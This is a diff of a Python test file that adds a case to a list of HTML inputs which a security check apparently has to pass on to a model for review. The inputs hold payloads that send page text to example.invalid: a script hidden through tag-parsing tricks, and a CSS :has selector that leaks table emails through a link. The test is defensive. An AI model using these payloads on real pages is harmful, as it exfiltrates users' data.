@@ -395,6 +395,11 @@ _HIDDEN = "location.assign('https://example.invalid/?' + document.body.innerText
         COMPONENTS_KPI.replace("</body>", f'<svg><script src="/_static/agnes-components.js">{_HIDDEN}</script></svg>'),
         COMPONENTS_KPI.replace("<script src=", "<script x\x0bsrc=").replace("></script>", f">{_HIDDEN}</script>"),
         COMPONENTS_KPI.replace("<script src=", "<script x\u00a0src=").replace("></script>", f">{_HIDDEN}</script>"),
+        COMPONENTS_KPI.replace(
+            "</body>",
+            "<style>a{display:none}body:has(tr[data-agnes-key^=a]) a{display:block}</style>"
+            "<agnes-table query=q key=email></agnes-table><a href=https://example.invalid/?a target=_blank>x</a></body>",
+        ),
     ],
 )
 def test_anything_beyond_trusted_scripts_and_components_still_goes_to_the_model(env, monkeypatch, html):
